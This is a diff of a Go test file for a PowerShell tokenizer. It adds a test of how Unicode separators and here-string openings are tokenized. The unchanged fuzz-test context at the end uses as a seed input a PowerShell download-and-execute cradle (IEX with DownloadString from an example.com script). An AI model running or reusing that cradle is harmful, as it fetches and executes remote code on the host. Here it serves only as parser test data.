@@ -425,6 +425,31 @@ func TestTrivia(t *testing.T) {
 	}
 }
 
+// PowerShell's whitespace is every Unicode separator (Zs, Zl, Zp), but
+// only \r and \n end a line.
+func TestUnicodeSeparators(t *testing.T) {
+	for _, sp := range []string{" ", "\u00a0", "\u0085", "\u2003", "\u3000", "\u2028", "\u2029"} {
+		var got []string
+		for _, tk := range Tokenize("cmd" + sp + "-ov" + sp + "x") {
+			got = append(got, tk.Kind.String()+":"+tk.Value)
+		}
+		if g, want := strings.Join(got, "|"), "Word:cmd|Space:"+sp+"|Param:ov|Space:"+sp+"|Word:x"; g != want {
+			t.Errorf("%q: %q, want %q", sp, g, want)
+		}
+		// Any whitespace may follow a here-string's opening quote.
+		for _, q := range []string{"'", "\""} {
+			toks := Tokenize("@" + q + sp + "\na\n" + q + "@\nb")
+			if len(toks) != 3 || toks[0].Value != "a" || toks[1].Kind != Newline || toks[2].Value != "b" {
+				t.Errorf("here-string @%s%q: %v", q, sp, toks)
+			}
+		}
+	}
+	// A separator is not the newline a here-string needs.
+	if toks := Tokenize("@'\u2028a\n'@"); toks[0].Kind == StringLit && toks[0].Value == "a" {
+		t.Errorf("U+2028 opened a here-string: %v", toks)
+	}
+}
+
 func FuzzTokenize(f *testing.F) {
 	for _, s := range []string{
 		"IEX (New-Object Net.WebClient).DownloadString('http://example.com/a.ps1')",
